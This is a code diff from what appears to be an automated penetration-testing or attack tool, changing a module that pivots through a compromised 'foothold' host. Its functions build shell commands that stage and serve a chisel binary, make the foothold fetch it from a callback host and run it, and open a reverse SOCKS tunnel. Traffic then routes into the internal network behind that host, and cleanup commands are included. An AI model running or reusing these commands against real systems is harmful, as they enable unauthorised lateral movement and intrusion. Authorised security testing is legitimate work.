@@ -112,7 +112,7 @@ def server_command(ctrl_port: int) -> str:
     """Container-side: stage the chisel binary for download and run the chisel
     server in reverse mode so a client can request a SOCKS proxy."""
     return (f"mkdir -p {_PIVOT_DIR} && cp {CHISEL_PATH} {_PIVOT_DIR}/chisel && "
-            f"pkill -f '^chisel server' 2>/dev/null; "
+            f"pkill -f '^chisel server -p {ctrl_port}( |$)' 2>/dev/null; "
             f"nohup chisel server -p {ctrl_port} --reverse >/tmp/rc-chisel-server.log 2>&1 & "
             f"echo started")
 
@@ -120,7 +120,7 @@ def server_command(ctrl_port: int) -> str:
 def http_serve_command(http_port: int) -> str:
     """Container-side: serve the staged chisel binary so the foothold can pull it
     over the same network it used to dial back."""
-    return (f"pkill -f '^python3 -m http.server {http_port}' 2>/dev/null; "
+    return (f"pkill -f '^python3 -m http.server {http_port}( |$)' 2>/dev/null; "
             f"cd {_PIVOT_DIR} && nohup python3 -m http.server {http_port} "
             f">/tmp/rc-chisel-http.log 2>&1 & echo started")
 
@@ -136,7 +136,7 @@ def fetch_command(callback_host: str, http_port: int) -> str:
 def client_command(callback_host: str, ctrl_port: int, socks_port: int) -> str:
     """Foothold-side: dial back to the chisel server and expose a reverse SOCKS
     proxy on the server at 127.0.0.1:<socks_port>."""
-    return (f"pkill -f 'chisel client' 2>/dev/null; "
+    return (f"pkill -f '^{re.escape(_REMOTE_CHISEL)} client' 2>/dev/null; "
             f"nohup {_REMOTE_CHISEL} client {callback_host}:{ctrl_port} "
             f"R:127.0.0.1:{socks_port}:socks >/tmp/.rc-chisel.log 2>&1 & echo started")
 
@@ -158,15 +158,16 @@ def proxychains_wrap(command: str, active: bool) -> str:
     Returns the command unchanged when no pivot is active."""
     if not active:
         return command
-    return f"proxychains4 -f {_PROXYCHAINS_CONF} {command}"
+    return f"proxychains4 -q -f {_PROXYCHAINS_CONF} {command}"
 
 
 def foothold_teardown_command() -> str:
-    return f"pkill -f 'chisel client' 2>/dev/null; rm -f {_REMOTE_CHISEL}; echo done"
+    return f"pkill -f '^{re.escape(_REMOTE_CHISEL)} client' 2>/dev/null; rm -f {_REMOTE_CHISEL}; echo done"
 
 
-def container_teardown_command() -> str:
-    return "pkill -f '^chisel server' 2>/dev/null; pkill -f '^python3 -m http.server' 2>/dev/null; true"
+def container_teardown_command(ctrl_port: int, http_port: int) -> str:
+    return (f"pkill -f '^chisel server -p {ctrl_port} --reverse$' 2>/dev/null; "
+            f"pkill -f '^python3 -m http.server {http_port}$' 2>/dev/null; true")
 
 
 # ---- pivot manager -------------------------------------------------------------
@@ -201,28 +202,29 @@ class PivotManager:
         dict; on success the backend's proxy env routes through the foothold."""
         self.shell_id = shell_id
         runner = FootholdRunner(self.bus, shell_id)
-        # Container side: chisel server + a short-lived HTTP server to hand the
-        # foothold the chisel binary + the proxychains config.
-        await self.backend.run(server_command(self.ctrl_port))
-        await self.backend.run(http_serve_command(self.http_port))
-        await self.backend.run(write_proxychains_conf_command(self.socks_port))
-        # Foothold side: pull chisel, then start the reverse-SOCKS client.
-        fetched = await runner.run(fetch_command(self.callback_host, self.http_port), timeout=60)
-        if "fetched" not in fetched.output:
-            return {"ok": False, "detail": "foothold could not fetch chisel (no curl/wget or callback unreachable)"}
-        await runner.run(client_command(self.callback_host, self.ctrl_port, self.socks_port), timeout=20)
-        # Container side: wait for the SOCKS proxy to come up.
-        up = await self.backend.run(socks_wait_command(self.socks_port))
-        if "PIVOT_UP" not in (up.output or ""):
-            return {"ok": False, "detail": "SOCKS proxy did not come up; the foothold may not have dialed back"}
-        # Route subsequent tool traffic through the pivot.
-        self._prev_env = dict(getattr(self.backend, "proxy_env", {}) or {})
-        env = getattr(self.backend, "proxy_env", None)
-        if env is not None:
-            env.update(proxy_env_from_url(self.socks_url))
-        self.active = True
-        return {"ok": True, "socks": self.socks_url, "shellId": shell_id,
-                "note": "Tool traffic now routes through the foothold. Record internal hosts with source 'pivot'."}
+        try:
+            await self.backend.run(server_command(self.ctrl_port))
+            await self.backend.run(http_serve_command(self.http_port))
+            await self.backend.run(write_proxychains_conf_command(self.socks_port))
+            fetched = await runner.run(fetch_command(self.callback_host, self.http_port), timeout=60)
+            if "fetched" not in fetched.output:
+                await self.close()
+                return {"ok": False, "detail": "foothold could not fetch chisel (no curl/wget or callback unreachable)"}
+            await runner.run(client_command(self.callback_host, self.ctrl_port, self.socks_port), timeout=20)
+            up = await self.backend.run(socks_wait_command(self.socks_port))
+            if "PIVOT_UP" not in (up.output or ""):
+                await self.close()
+                return {"ok": False, "detail": "SOCKS proxy did not come up; the foothold may not have dialed back"}
+            self._prev_env = dict(getattr(self.backend, "proxy_env", {}) or {})
+            env = getattr(self.backend, "proxy_env", None)
+            if env is not None:
+                env.update(proxy_env_from_url(self.socks_url))
+            self.active = True
+            return {"ok": True, "socks": self.socks_url, "shellId": shell_id,
+                    "note": "Tool traffic now routes through the foothold. Record internal hosts with source 'pivot'."}
+        except BaseException:
+            await self.close()
+            raise
 
     async def close(self) -> None:
         """Tear down the tunnel and restore the prior proxy env. Best effort."""
@@ -234,7 +236,7 @@ class PivotManager:
         except Exception:
             pass
         try:
-            await self.backend.run(container_teardown_command())
+            await self.backend.run(container_teardown_command(self.ctrl_port, self.http_port))
         except Exception:
             pass
         env = getattr(self.backend, "proxy_env", None)
